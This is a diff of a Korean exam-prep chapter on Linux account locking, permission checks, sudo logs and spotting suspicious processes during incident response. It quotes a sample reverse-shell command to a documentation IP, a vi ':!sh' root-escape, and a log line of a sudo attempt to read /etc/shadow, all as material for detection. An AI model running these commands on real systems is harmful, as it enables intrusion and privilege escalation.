@@ -170,7 +170,7 @@ sysbak /bin/bash</code></pre>
 <li><code>id</code>: 계정의 UID, 기본 그룹(GID), 보조 그룹을 한 줄로 보여 준다. kim이 <strong>wheel 그룹</strong>에 들어 있으므로 su 사용 제한이 wheel 기준이라면 kim은 su를 쓸 수 있다(4절).</li>
 <li><code>getent</code>: /etc/passwd 파일만이 아니라 NSS(Name Service Switch) 설정에 따라 LDAP(Lightweight Directory Access Protocol) 같은 외부 디렉터리까지 조회한다. 파일에 없는 계정이 로그인한다면 <code>getent</code>로 출처를 확인한다.</li>
 <li><code>awk -F: '$3==0'</code>: 콜론으로 나눈 셋째 필드(UID)가 0인 줄을 뽑는다. <strong>root 외에 sysbak</strong>이 나오면 UID 0 계정이 둘이다. 판단: 취약.</li>
-<li><code>awk -F: '$2==""' /etc/shadow</code>: 해시 필드가 빈 계정을 찾는다. 빈 해시는 패스워드 없이 로그인할 수 있는 상태다(PAM[Pluggable Authentication Modules] 설정에 nullok가 있으면 실제로 통과된다).</li>
+<li><code>awk -F: '$2==""' /etc/shadow</code>: 해시 필드가 빈 계정을 찾는다. 빈 해시는 패스워드 없이 로그인할 수 있는 상태다(PAM[Pluggable Authentication Modules] 설정의 pam_unix 줄에 빈 패스워드 로그인을 허용하는 옵션 nullok가 있으면 실제로 통과된다).</li>
 <li>셸이 nologin·false가 아닌 계정 목록에서 sync·shutdown·halt는 배포판이 원래 두는 특수 계정이다(로그인하면 해당 명령만 실행된다). 판단할 대상은 사람이 쓰지 않는 서비스 계정에 <code>/bin/bash</code>가 붙어 있는 경우다.</li>
 </ul>
 
@@ -195,7 +195,8 @@ sysbak /bin/bash</code></pre>
 <defs><marker id="k02a3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
 <text x="120" y="20" class="t-c t-b">명령</text><text x="400" y="20" class="t-c t-b">바뀌는 필드 (전 → 후)</text><text x="640" y="20" class="t-c t-b">막는 것</text>
 <rect x="10" y="32" width="220" height="70" rx="6" class="bx-proc"/>
-<text x="120" y="60" class="t-c t-m">passwd -l kim</text><text x="120" y="84" class="t-c t-m">usermod -L kim</text>
+<text x="20" y="48" class="t-sb">방법 A</text>
+<text x="120" y="68" class="t-c t-m">passwd -l kim</text><text x="120" y="90" class="t-c t-m">usermod -L kim</text>
 <rect x="250" y="32" width="300" height="70" rx="6" class="bx-key"/>
 <text x="262" y="56" class="t-sk">shadow ② 해시 앞에 ! 를 붙인다</text>
 <text x="262" y="80" class="t-m">$6$Qx..</text><text x="400" y="80" class="t-m">→</text><text x="420" y="80" class="t-m t-b">!$6$Qx..</text>
@@ -203,7 +204,8 @@ sysbak /bin/bash</code></pre>
 <rect x="570" y="32" width="140" height="70" rx="6" class="bx-cipher"/>
 <text x="640" y="58" class="t-c t-sk">패스워드 인증만</text><text x="640" y="80" class="t-c t-sb">SSH 키는 통과</text>
 <rect x="10" y="120" width="220" height="70" rx="6" class="bx-proc"/>
-<text x="120" y="150" class="t-c t-m">usermod -e 1 kim</text><text x="120" y="174" class="t-c t-s">(계정 만료일을 1970-01-02로)</text>
+<text x="20" y="136" class="t-sb">방법 B</text>
+<text x="120" y="158" class="t-c t-m">usermod -e 1 kim</text><text x="120" y="180" class="t-c t-s">(계정 만료일을 1970-01-02로)</text>
 <rect x="250" y="120" width="300" height="70" rx="6" class="bx-key"/>
 <text x="262" y="144" class="t-sk">shadow ⑧ 계정 만료일</text>
 <text x="262" y="168" class="t-m">(빈칸)</text><text x="400" y="168" class="t-m">→</text><text x="420" y="168" class="t-m t-b">1</text>
@@ -211,16 +213,17 @@ sysbak /bin/bash</code></pre>
 <rect x="570" y="120" width="140" height="70" rx="6" class="bx-proc"/>
 <text x="640" y="146" class="t-c t-sk">PAM 계정 검사에서</text><text x="640" y="168" class="t-c t-sk">모든 인증 수단 거부</text>
 <rect x="10" y="208" width="220" height="70" rx="6" class="bx-proc"/>
-<text x="120" y="236" class="t-c t-m">usermod -s</text><text x="120" y="260" class="t-c t-m">/sbin/nologin kim</text>
+<text x="20" y="224" class="t-sb">방법 C</text>
+<text x="120" y="246" class="t-c t-m">usermod -s</text><text x="120" y="268" class="t-c t-m">/sbin/nologin kim</text>
 <rect x="250" y="208" width="300" height="70" rx="6" class="bx-key"/>
 <text x="262" y="232" class="t-sk">passwd ⑦ 로그인 셸</text>
 <text x="262" y="256" class="t-m">/bin/bash</text><text x="400" y="256" class="t-m">→</text><text x="420" y="256" class="t-m t-b">/sbin/nologin</text>
 <path d="M230 243 L250 243" class="ln" marker-end="url(#k02a3)"/>
 <rect x="570" y="208" width="140" height="70" rx="6" class="bx-cipher"/>
 <text x="640" y="234" class="t-c t-sk">대화형 셸만</text><text x="640" y="256" class="t-c t-sb">셸 없는 사용은 통과</text>
-<text x="360" y="306" class="t-c t-s">퇴사자·침해 계정을 확실히 막으려면 ① + ② (필요하면 ③과 authorized_keys 제거까지) 함께 한다</text>
+<text x="360" y="306" class="t-c t-s">퇴사자·침해 계정을 확실히 막으려면 방법 A + B (필요하면 C와 authorized_keys 제거까지) 함께 한다</text>
 </svg>
-<figcaption><b>그림 K02-3</b> 계정 잠금(Account Lockout) 방법 세 가지. 패스워드 잠금(①)은 해시 앞에 <code>!</code>를 붙여(RHEL의 <code>passwd -l</code>은 <code>!!</code>) 해시를 깨뜨릴 뿐 SSH(Secure Shell) 공개키(Public Key) 인증을 막지 않는다. 계정 만료(②)가 계정 자체를 막는다.</figcaption>
+<figcaption><b>그림 K02-3</b> 계정 잠금(Account Lockout) 방법 세 가지. 패스워드 잠금(방법 A)은 해시 앞에 <code>!</code>를 붙여(RHEL의 <code>passwd -l</code>은 <code>!!</code>) 해시를 깨뜨릴 뿐 SSH(Secure Shell) 공개키(Public Key) 인증을 막지 않는다. 계정 만료(방법 B)가 계정 자체를 막는다. 원문자 ②⑦⑧은 2절 표와 그림 K02-2의 필드 번호다.</figcaption>
 </figure>
 
 <pre><code># passwd -l kim
@@ -252,8 +255,17 @@ kim LK 2026-11-01 1 90 7 30 (Password locked.)
 <div class="trap"><strong>자주 틀리는 점</strong>
 <ul>
 <li><code>grep ':0:' /etc/passwd</code>는 GID 0이나 다른 필드의 0도 잡는다. UID만 보려면 필드를 지정하는 <code>awk -F: '$3==0'</code>을 쓴다.</li>
-<li>UID 0 계정은 PID 1(systemd)과 UID가 같아서 <code>userdel sysbak</code>·<code>usermod -u 1005 sysbak</code>가 "user sysbak is currently used by process 1"로 거부된다. 이때는 <code>userdel -f sysbak</code>을 쓰거나 <code>vipw</code>로 UID를 고친 뒤 삭제한다(답안의 조치 문구는 그대로 써도 된다).</li>
-<li>shadow ② 필드의 <code>!!</code>(RHEL에서 패스워드를 한 번도 설정하지 않은 새 계정, 또는 <code>passwd -l</code>로 잠근 계정. 잠근 경우에는 <code>!!</code> 뒤에 해시가 이어진다)와 <code>*</code>(시스템 계정)도 패스워드 로그인이 불가능한 상태다. "빈칸"과 혼동하지 않는다. 빈칸만 패스워드 없음이다.</li>
+<li><code>userdel</code>·<code>usermod</code>는 그 계정의 UID로 실행 중인 프로세스가 있으면 작업을 거부한다. UID 0 계정은 PID 1(systemd)과 UID가 같으므로 <code>userdel sysbak</code>·<code>usermod -u 1005 sysbak</code>가 "user sysbak is currently used by process 1"로 거부된다. 실무에서는 <code>userdel -f sysbak</code>을 쓰거나 <code>vipw</code>로 UID를 고친 뒤 삭제한다. 시험 답안의 조치는 위 표처럼 <code>userdel</code> 또는 <code>usermod -u</code>로 써도 정답이다.</li>
+<li>shadow ② 필드의 값은 아래처럼 읽는다. 빈칸만 "패스워드 없음"이고, 나머지는 모두 패스워드 로그인이 불가능한 상태다.
+<div class="tbl-wrap"><table>
+<thead><tr><th>② 필드</th><th>뜻</th><th>패스워드 로그인</th></tr></thead>
+<tbody>
+<tr><td>(빈칸)</td><td>패스워드 없음</td><td>가능할 수 있다(취약)</td></tr>
+<tr><td><code>!!</code> 단독</td><td>RHEL에서 패스워드를 한 번도 설정하지 않은 새 계정</td><td>불가</td></tr>
+<tr><td><code>!!$6$…</code></td><td>RHEL <code>passwd -l</code>로 잠근 계정(원래 해시가 뒤에 남는다)</td><td>불가</td></tr>
+<tr><td><code>!$6$…</code></td><td><code>usermod -L</code> 또는 Debian·Ubuntu <code>passwd -l</code>로 잠근 계정</td><td>불가</td></tr>
+<tr><td><code>*</code></td><td>시스템 계정(처음부터 패스워드를 두지 않음)</td><td>불가</td></tr>
+</tbody></table></div></li>
 <li><code>userdel kim</code>은 홈 디렉터리를 남긴다. 홈과 메일 스풀까지 지우려면 <code>userdel -r kim</code>. 지운 계정의 UID로 남은 파일은 소유자 없는 파일이 되므로 <code>find / \( -nouser -o -nogroup \) -print</code>로 찾는다.</li>
 </ul>
 </div>
@@ -337,7 +349,7 @@ PASS_WARN_AGE   7</code></pre>
 </div>
 
 <div class="deep"><strong>심화 — 패스워드 잠금이 SSH 키를 막지 못하는 이유</strong>
-<p>리눅스 로그인은 PAM의 네 단계 가운데 auth(본인 확인)와 account(계정이 지금 쓸 수 있는 상태인가)를 차례로 거친다. <code>passwd -l</code>이 바꾸는 해시는 auth 단계에서 pam_unix가 패스워드를 비교할 때만 쓰인다. SSH 공개키 인증은 sshd가 auth 단계를 스스로 처리하므로 해시를 보지 않는다. 반면 계정 만료일(⑧)은 account 단계에서 검사되고, 공개키로 들어온 세션도 sshd가 PAM account 단계(또는 sshd 자체의 만료 검사)를 거치므로 막힌다. shadow(5) 설명서는 계정 만료일 값 0이 "만료 없음"과 "1970-01-01 만료" 두 가지로 해석될 수 있어 쓰지 말라고 하고, usermod 설명서는 계정을 막으려면 만료일을 1로 두라고 권한다. 그래서 이 장은 <code>usermod -e 1</code>을 쓴다.</p>
+<p>리눅스 로그인은 PAM의 네 단계(auth·account·password·session) 가운데 auth(본인 확인)와 account(계정이 지금 쓸 수 있는 상태인가)를 차례로 거친다. 나머지 password는 패스워드를 바꿀 때, session은 로그인 전후 환경(홈 마운트·로그 기록 등)을 준비할 때 쓰인다. <code>passwd -l</code>이 바꾸는 해시는 auth 단계에서 pam_unix가 패스워드를 비교할 때만 쓰인다. SSH 공개키 인증은 sshd가 auth 단계를 스스로 처리하므로 해시를 보지 않는다. 반면 계정 만료일(⑧)은 account 단계에서 검사되고, 공개키로 들어온 세션도 sshd가 PAM account 단계(또는 sshd 자체의 만료 검사)를 거치므로 막힌다. shadow(5) 설명서는 계정 만료일 값 0이 "만료 없음"과 "1970-01-01 만료" 두 가지로 해석될 수 있어 쓰지 말라고 하고, usermod 설명서는 계정을 막으려면 만료일을 1로 두라고 권한다. 그래서 이 장은 <code>usermod -e 1</code>을 쓴다.</p>
 </div>
 
 <!-- ====================================================== 4 -->
@@ -405,7 +417,7 @@ root    ALL=(ALL)       ALL
 <ul>
 <li><code>visudo -c</code>: sudoers 문법을 검사한다. sudoers는 반드시 <code>visudo</code>로 편집한다. 문법 오류가 있는 채로 저장되면 sudo 자체가 동작하지 않아 관리자 권한을 잃을 수 있기 때문이다.</li>
 <li><code>backup ALL=(root) NOPASSWD: /usr/bin/rsync</code>: backup 계정은 rsync 하나만 패스워드 없이 root로 실행한다. 자동화 계정에 흔한 형태다. 다만 rsync도 옵션(<code>-e</code>로 원격 셸 명령 지정)에 따라 임의 명령을 실행시킬 수 있으므로 인자까지 제한하는 것이 안전하다.</li>
-<li><code>dev ... /usr/bin/vi ...</code>: 취약. 편집기의 셸 탈출로 root 셸을 얻는다. <code>sudoedit</code>로 바꾼다.</li>
+<li><code>dev ... /usr/bin/vi ...</code>: 취약. vi 안에서 <code>:!sh</code>를 치면 vi가 root로 돌고 있으므로 root 셸이 열린다(셸 탈출). 명령 칸을 <code>sudoedit</code>로 바꾼다: <code>dev ALL=(root) sudoedit /etc/httpd/conf/httpd.conf</code>. 그러면 dev는 <code>sudoedit /etc/httpd/conf/httpd.conf</code>로 편집하고, 편집기는 dev 권한으로 임시 사본을 열며 저장할 때만 sudo가 root로 원본에 쓴다. less·more·find·awk·vim도 같은 셸 탈출이 있다.</li>
 <li><code>%wheel ALL=(ALL) ALL</code>: wheel 그룹은 모든 명령을 모든 계정으로 실행할 수 있다. 그룹 구성원 관리가 곧 관리자 관리다.</li>
 </ul>
 
@@ -436,12 +448,14 @@ Dec  7 03:18:10 web01 sudo[2290]:      kim : TTY=pts/1 ; PWD=/home/kim ; USER=ro
 Dec  7 03:18:10 web01 sudo[2290]: pam_unix(sudo:session): session opened for user root(uid=0) by kim(uid=1001)
 Dec  7 09:05:44 web01 su[3012]: pam_unix(su-l:session): session opened for user root(uid=0) by admin(uid=1000)
 Dec  7 09:06:02 web01 su[3020]: pam_unix(su-l:auth): authentication failure; logname=kim uid=1001 euid=0 tty=pts/2 ruser=kim rhost=  user=root
-Dec  7 09:06:04 web01 su[3020]: FAILED SU (to root) kim on pts/2</code></pre>
+Dec  7 09:06:04 web01 su[3020]: FAILED SU (to root) kim on pts/2
+Dec  7 09:07:15 web01 sudo[3041]:      lee : user NOT in sudoers ; TTY=pts/3 ; PWD=/home/lee ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow</code></pre>
 
 <ul>
-<li>1행: 03:18 kim이 <code>sudo bash</code>로 <strong>root 셸</strong>을 열었다. <code>sudo -i</code>여도 COMMAND는 셸 경로로 남는다(RHEL 계열에서는 이때 2행의 PAM 서비스 이름이 <code>sudo-i</code>로 찍힐 수 있다). COMMAND가 셸이면 그 뒤 명령은 sudo 로그에 남지 않는다. 이 지점부터는 감사 로그(Audit Log, 14절)나 셸 히스토리로 추적한다.</li>
+<li>1행: 03:18 kim이 <code>sudo bash</code>로 <strong>root 셸</strong>을 열었다. <code>sudo -i</code>여도 COMMAND는 셸 경로로 남는다(배포판에 따라 2행의 PAM 서비스 이름이 달라질 수 있지만 판단에는 영향이 없다). COMMAND가 셸이면 그 뒤 명령은 sudo 로그에 남지 않는다. 이 지점부터는 감사 로그(Audit Log, 14절)나 셸 히스토리로 추적한다.</li>
 <li>3행: admin이 su로 root가 되었다. <code>by admin(uid=1000)</code>이 원래 사용자다.</li>
 <li>4~5행: kim이 su로 root가 되려다 실패했다. kim은 sudo로 root가 될 수 있는 계정인데도 su를 시도했다는 점이 이상 행위 단서가 될 수 있다.</li>
+<li>6행: <code>user NOT in sudoers</code>는 sudoers에 아무 권한도 없는 lee가 sudo를 시도해 <strong>거부</strong>된 기록이다. 명령은 실행되지 않았지만 권한 상승(Privilege Escalation) 시도로 본다. sudoers에 권한은 있으나 허락되지 않은 명령을 시도했다면 <code>command not allowed</code>로 남는다.</li>
 </ul>
 
 <div class="tip"><strong>답안 쓰는 법</strong>
@@ -476,7 +490,7 @@ drwxrwxrwx.  3 lee    lee     98 Nov 30 17:02 lee</code></pre>
 
 <ul>
 <li>/etc/passwd 644 root: 양호. 다만 <strong>수정 시각이 03:20</strong>이다. 새벽에 계정 파일이 바뀌었다는 것은 계정이 추가·변경되었다는 뜻이다(2절의 sysbak).</li>
-<li>/etc/shadow 000(<code>----------</code>): RHEL 계열의 기본값이다. root는 권한 비트와 상관없이 읽을 수 있으므로 문제없다(아래 심화). Debian·Ubuntu는 <code>-rw-r----- root shadow</code>(640)다. 두 값 모두 기준(400 이하 등 가이드가 정한 값)과 비교해 판단한다.</li>
+<li>/etc/shadow 000(<code>----------</code>): RHEL 계열의 기본값이다. root는 권한 비트와 상관없이 읽을 수 있으므로 문제없다(아래 심화). Debian·Ubuntu는 <code>-rw-r----- root shadow</code>(640)다. 점검 기준(소유자 root, 400 이하. <a href="k04-unix-vuln-check.html">실기 04장</a>)에 대 보면 RHEL의 000은 양호이고, Debian·Ubuntu의 640은 문자 그대로는 기준을 넘는다. 이 경우 점검자는 shadow 그룹을 운용하는 이유를 확인해 최종 판단한다.</li>
 <li>/etc/hosts 666: 취약. 누구나 이름 해석 결과를 바꿀 수 있다(파밍에 악용). <code>chmod 644 /etc/hosts</code>.</li>
 <li>/home/lee 777: 취약. 다른 사용자가 lee의 홈에 파일을 만들거나 지울 수 있고, <code>.bashrc</code>를 바꿔 lee가 로그인할 때 명령을 실행시킬 수 있다. <code>chmod 700 /home/lee</code>(또는 755).</li>
 <li>권한 문자열 끝의 <code>.</code>은 SELinux 보안 문맥, <code>+</code>는 ACL(Access Control List, 접근통제 목록)이 붙어 있다는 뜻이다. <code>+</code>가 보이면 9비트만으로 판단하지 말고 <code>getfacl</code>로 추가 권한을 확인한다.</li>
@@ -506,7 +520,7 @@ drwxrwxrwx.  3 lee    lee     98 Nov 30 17:02 lee</code></pre>
 <text x="22" y="294" class="t-sb">→ mtime은 옛날인데 ctime이 사고 시각이면: 시각 위조(타임스톰핑)나 권한 변경을 의심한다</text>
 <text x="22" y="316" class="t-s">ls -l = mtime · ls -lu = atime · ls -lc = ctime</text>
 </svg>
-<figcaption><b>그림 K02-7</b> <code>stat</code> 출력(일부 줄 간격 정리). 세 시각은 침해 분석의 기본 단서다. 03:20 내용이 바뀌었다(mtime·ctime). Birth가 같은 시각인 것은 useradd가 새 파일을 써서 바꿔치기(rename)했기 때문이다. 이때 inode가 새로 생기므로 그 전의 atime(03:18의 열람)은 남지 않고, 그 열람은 감사 로그로만 확인된다(14절). 지금의 Access는 그 뒤 로그인 처리 중 계정 정보를 읽은 시각이다.</figcaption>
+<figcaption><b>그림 K02-7</b> <code>stat</code> 출력(일부 줄 간격 정리). 세 시각은 침해 분석의 기본 단서다. 03:20 내용이 바뀌었다(mtime·ctime). Birth(생성 시각)까지 같은 까닭과 그 전의 열람 기록이 어디에 남는지는 14절 끝의 "5절과 14절의 inode가 다른 이유"에서 다룬다.</figcaption>
 </figure>
 
 <h3>권한 판정은 "처음 맞는 한 칸"만 본다</h3>
@@ -637,7 +651,7 @@ drwxrwxrwt.  9 root root 4096 Dec  7 03:21 /var/tmp</code></pre>
 
 <ul>
 <li>평소 목록, 곧 기준선(Baseline)과 비교하면 새로 생긴 SetUID 파일만 남는다. 점검 기준 "불필요한 SetUID·SetGID가 없을 것"은 이 비교로 판단한다.</li>
-<li>/tmp, /var/tmp의 <code>t</code>: 양호. 누구나 쓰지만 남의 파일은 지울 수 없다. 스티키 비트가 빠져 <code>drwxrwxrwx</code>라면 취약이다.</li>
+<li>/tmp, /var/tmp의 <code>t</code>: 양호. 누구나 쓰지만 남의 파일은 지울 수 없다. 스티키 비트가 빠져 <code>drwxrwxrwx</code>라면 취약이다. 디렉터리에서 파일을 지우거나 이름을 바꾸는 것은 디렉터리 내용을 바꾸는 일이라 디렉터리의 w 권한만으로 허용되기 때문이다. 그러면 아무나 남의 임시 파일을 지울 수 있고, 지운 자리에 같은 이름의 심볼릭 링크(Symbolic Link)를 만들어 바꿔치기할 수도 있다. root 프로그램이 그 이름으로 파일을 쓰면 링크가 가리키는 /etc/passwd 같은 중요 파일이 덮어써진다(심볼릭 링크 공격[Symbolic Link Attack]).</li>
 </ul>
 
 <div class="deep"><strong>심화 — bash 사본에 -p가 필요한 이유</strong>
@@ -654,9 +668,13 @@ drwxrwxrwt.  9 root root 4096 Dec  7 03:21 /var/tmp</code></pre>
 <div class="trap"><strong>자주 틀리는 점</strong>
 <ul>
 <li><code>-perm 4000</code>(앞 기호 없음)은 "정확히 4000"이라 SetUID 파일을 거의 찾지 못한다. <code>-perm -4000</code>이 정답이다.</li>
-<li><code>chmod 755</code>는 일반 파일의 SetUID·SetGID를 지운다. 그러나 GNU chmod는 <strong>디렉터리</strong>의 SetUID·SetGID 비트를 <code>755</code>는 물론 <code>0755</code>로도 지우지 않는다(디렉터리의 SetGID 상속을 실수로 깨지 않게 하려는 설계). 디렉터리에서 지우려면 기호(<code>chmod g-s</code>)나 앞에 0을 하나 더 붙인 <code>00755</code>를 쓴다.</li>
+<li><code>chmod 755</code>는 일반 파일의 SetUID·SetGID를 지운다. 디렉터리는 예외가 있다(아래 심화). 시험 답안에서 특수 비트를 지울 때는 기호(<code>chmod u-s</code>, <code>chmod g-s</code>)로 쓰면 파일·디렉터리 모두 틀리지 않는다.</li>
 <li>스티키 비트는 오늘날 실행 파일에는 의미가 없고 <strong>디렉터리</strong>에 쓴다.</li>
 </ul>
+</div>
+
+<div class="deep"><strong>심화(실무 참고) — 디렉터리의 SetGID는 8진수 755로 지워지지 않는다</strong>
+<p>GNU chmod는 <strong>디렉터리</strong>의 SetUID·SetGID 비트를 <code>755</code>는 물론 <code>0755</code>로도 지우지 않는다. 디렉터리의 SetGID 상속을 실수로 깨지 않게 하려는 설계다. 8진수로 지우려면 앞에 0을 하나 더 붙인 <code>00755</code>를 쓰고, 보통은 기호(<code>chmod g-s 디렉터리</code>)를 쓴다. 판(版)에 따라 동작이 다를 수 있는 구현 세부이므로 외울 대상은 아니다.</p>
 </div>
 
 <!-- ====================================================== 7 -->
@@ -720,15 +738,14 @@ $ mkdir -m 700 secret   ← umask와 무관하게 권한 지정
 <ul>
 <li><code>umask -S</code>의 기호는 <strong>남는</strong> 권한, 숫자는 <strong>끄는</strong> 비트다. 027 ↔ <code>u=rwx,g=rx,o=</code>.</li>
 <li>역산: "새 디렉터리가 750이 되게 하라" → 777에서 끌 비트 = 027. 파일은 640이 된다.</li>
-<li>RHEL 9와 Ubuntu 계열은 /etc/login.defs의 <code>UMASK</code> 값을 로그인 과정(PAM의 pam_umask 등)에서 적용한다. /etc/bashrc의 한 줄은 umask가 0으로 남은 비로그인 셸에만 022를 준다.</li>
-<li>RHEL 8 이하는 /etc/profile·/etc/bashrc에 "UID가 199보다 크고 사용자 이름과 기본 그룹 이름이 같으면(개인 그룹) 002, 아니면(root 등) 022"라는 조건문이 있었다. 옛 교재의 <code>umask 002</code>·<code>umask 022</code> 두 줄 출력이 이것이다.</li>
+<li>기본 umask는 /etc/login.defs의 <code>UMASK</code>나 /etc/profile·/etc/bashrc에서 정해진다. 어느 파일이 실제로 적용되는지는 배포판·판마다 다르다(아래 심화). 점검에서는 두 곳을 모두 본다.</li>
 <li>점검 조치: login.defs의 <code>UMASK</code>와 /etc/profile의 umask를 022 이상(예: 027)으로 맞춘다.</li>
 </ul>
 
 <div class="tip"><strong>답안 쓰는 법</strong>
 <ul>
 <li>계산 문제는 답만 쓰지 말고 자리별 계산을 한 줄 보인다: "파일: 666에서 각 자리의 umask 비트를 끔 → 6·(6−2)·(6−6)=640, rw-r-----".</li>
-<li>"umask 022 이상"의 판단: 그룹·기타 자리 모두에 w(2) 비트가 켜져 있으면(2, 3, 6, 7) 양호. 027·077은 양호, 002·020은 취약.</li>
+<li>"umask 022 이상"의 "이상"은 숫자 크기가 아니라 "022의 비트를 모두 포함한다"는 뜻이다. 그래서 자리별로 본다. 그룹·기타 자리 모두에 w(2) 비트가 켜져 있으면(2, 3, 6, 7) 양호. 027·077은 양호, 002·020·030은 취약(030은 숫자로는 022보다 크지만 기타 자리가 0이라 기타 사용자의 쓰기를 끄지 못한다).</li>
 </ul>
 </div>
 
@@ -738,6 +755,10 @@ $ mkdir -m 700 secret   ← umask와 무관하게 권한 지정
 <li>umask는 이미 있는 파일을 바꾸지 않는다. 기존 파일은 chmod로 고친다.</li>
 <li>프로그램이 처음부터 600을 요청하면(ssh-keygen이 만드는 개인키[Private Key] 등) umask가 022여도 600이다. "umask로 결과가 정해진다"는 일반 요청값(666·777)을 전제로 한 말이다.</li>
 </ul>
+</div>
+
+<div class="deep"><strong>심화(실무 참고) — 기본 umask가 정해지는 곳은 판마다 다르다</strong>
+<p>RHEL 9와 Ubuntu 계열은 /etc/login.defs의 <code>UMASK</code> 값을 로그인 과정(PAM의 pam_umask 등)에서 적용하고, /etc/bashrc의 <code>[ `umask` -eq 0 ] &amp;&amp; umask 022</code> 한 줄은 umask가 0으로 남은 비로그인 셸에만 022를 준다. RHEL 8 이하는 /etc/profile·/etc/bashrc에 "UID가 199보다 크고 사용자 이름과 기본 그룹 이름이 같으면(개인 그룹) 002, 아니면(root 등) 022"라는 조건문이 있었다. 옛 교재의 <code>umask 002</code>·<code>umask 022</code> 두 줄 출력이 이것이다. 시험에서는 "login.defs의 UMASK와 /etc/profile의 umask를 점검한다"까지만 알면 된다.</p>
 </div>
 
 <!-- ====================================================== 8 -->
@@ -754,7 +775,7 @@ apache      1201    1180  0 Dec05 ?        00:00:00  \_ /usr/sbin/httpd -DFOREGR
 apache      4410    1201  0 14:31 ?        00:00:00  |   \_ sh -c bash -i &gt;&amp; /dev/tcp/203.0.113.45/4444 0&gt;&amp;1
 apache      4411    4410  0 14:31 ?        00:00:00  |       \_ bash -i</code></pre>
 
-<p>(머리글 줄은 설명을 위해 붙였다. 실제로 grep을 거치면 빠진다.) 이 예는 웹 서버 www02에서 12월 5일에 있었던 별도 사건이다.</p>
+<p>(머리글 줄은 설명을 위해 붙였다. 실제로 grep을 거치면 빠진다.) 이 예는 웹 서버 www02에서 12월 5일에 있었던 별도 사건이다. 이 장의 다른 예시 출력은 모두 15절에서 하나로 묶는 web01 사건에서 나왔다.</p>
 
 <figure class="fig">
 <svg viewBox="0 0 720 300" role="img" aria-labelledby="k02f12t" xmlns="http://www.w3.org/2000/svg"><title id="k02f12t">웹 서버 프로세스 아래에 생긴 셸</title>
@@ -781,7 +802,7 @@ apache      4411    4410  0 14:31 ?        00:00:00  |       \_ bash -i</code></
 <ul>
 <li>열: UID(실행 계정), PID, PPID(부모 PID), C(CPU 사용률), STIME(시작 시각, 하루가 지나면 날짜), TTY(제어 단말, 데몬은 <code>?</code>), TIME(누적 CPU 시간), CMD(명령줄).</li>
 <li>4410의 명령 <code>bash -i &gt;&amp; /dev/tcp/203.0.113.45/4444 0&gt;&amp;1</code>: bash가 203.0.113.45의 4444번 포트로 TCP(Transmission Control Protocol) 연결을 열고 표준 출력·오류(<code>&gt;&amp;</code>)와 표준 입력(<code>0&gt;&amp;1</code>)을 그 소켓으로 돌린다. 방화벽(Firewall)이 들어오는 연결은 막아도 나가는 연결은 열어 두는 경우가 많아 쓰는 방식이다. 리버스 셸(Reverse Shell)과 웹셸(Web Shell)의 분석은 <a href="k18-incident-scenarios.html">실기 18장</a>에서 다룬다.</li>
-<li>조치 순서: 증거 수집(<code>ls -l /proc/4410/</code>, <code>lsof -p 4410</code>, 웹 루트의 최근 변경 파일) → 프로세스 종료 → 웹셸 파일 제거와 업로드 취약점 수정 → 출발지 IP 차단.</li>
+<li>조치 순서: 증거 수집(<code>ls -l /proc/4410/</code>, <code>lsof -p 4410</code>, 웹 루트의 최근 변경 파일) → 재실행 경로 확인(웹셸 파일, 웹 서버 계정의 crontab) → 프로세스 종료 → 웹셸 파일 제거와 업로드 취약점 수정 → 출발지 IP 차단.</li>
 </ul>
 
 <h3>ps aux: 상태·자원·위장 이름을 본다</h3>
@@ -858,6 +879,7 @@ Uid:    0       0       0       0
 <div class="tip"><strong>답안 쓰는 법</strong>
 <ul>
 <li>단답 "특정 프로세스가 연 파일과 네트워크 연결을 보는 명령" → <code>lsof -p PID</code>. "포트를 연 프로세스" → <code>lsof -i :31337</code> 또는 <code>ss -tlnp</code>.</li>
+<li>단답 "디스크에서 지워졌지만 프로세스가 아직 열고 있는 파일을 한 번에 찾는 명령" → <code>lsof +L1</code>. <code>+L1</code>은 링크 수(이름 수)가 1 미만, 곧 0인 열린 파일만 고른다. 출력 끝에 <code>(deleted)</code>가 붙는다. 특정 프로세스 하나는 <code>ls -l /proc/PID/exe</code>로 본다.</li>
 <li>서술 "ps 결과에서 의심 프로세스를 고른 근거"는 네 축으로: ① 부모(웹·DB 데몬 아래의 셸) ② 계정(서비스 계정이 대화형 셸) ③ 경로(/tmp, /dev/shm, 숨김 이름, deleted 표시) ④ 연결(낯선 포트 대기, 외부로 나가는 연결).</li>
 </ul>
 </div>
@@ -896,6 +918,7 @@ TERM
     PID STAT CMD
    5120 Tl   [kworker/0:2]
 # (증거 수집: /proc/5120 복사, 메모리 덤프, lsof, ss)
+# (재실행 경로 확인: crontab -l, /etc/cron.d, atq, systemctl list-units, list-timers)
 # kill -9 5120
 # pkill -u apache -f 'bash -i'   ← apache 계정의, 명령줄에 'bash -i'가 든 프로세스
 # killall httpd                  ← 이름이 httpd인 프로세스 모두</code></pre>
@@ -905,7 +928,10 @@ TERM
 </div>
 
 <div class="tip"><strong>답안 쓰는 법</strong>
-"kill -9 대신 먼저 kill -15를 쓰는 이유": SIGTERM은 프로세스가 처리기를 실행해 파일을 닫고 자원을 정리한 뒤 끝날 기회를 준다. SIGKILL은 가로챌 수 없어 커널이 즉시 끝내므로 데이터 손상·잠금 파일 잔존이 생길 수 있다. 침해 대응에서는 종료 전에 SIGSTOP으로 멈추고 증거를 수집한다.
+<ul>
+<li>"kill -9 대신 먼저 kill -15를 쓰는 이유": SIGTERM은 프로세스가 처리기를 실행해 파일을 닫고 자원을 정리한 뒤 끝날 기회를 준다. SIGKILL은 가로챌 수 없어 커널이 즉시 끝내므로 데이터 손상·잠금 파일 잔존이 생길 수 있다.</li>
+<li>"의심 프로세스를 종료하기 전에 할 일" 순서: <strong>STOP → 증거 확보 → 재실행 경로 확인 → KILL</strong>. ① <code>kill -STOP PID</code>로 얼린다 ② 실행 파일(<code>cp /proc/PID/exe</code>)·명령줄·열린 파일·연결(<code>lsof -p</code>, <code>ss -tnp</code>)을 기록한다 ③ 그 프로세스를 다시 띄울 경로, 곧 cron·at 작업, systemd 유닛·타이머, 부모 프로세스를 확인한다(11절, 10절). 이것을 남긴 채 죽이면 곧 다시 실행된다 ④ 출발지 차단 후 <code>kill -9 PID</code>.</li>
+</ul>
 </div>
 
 <div class="trap"><strong>자주 틀리는 점</strong>
@@ -953,10 +979,10 @@ TERM
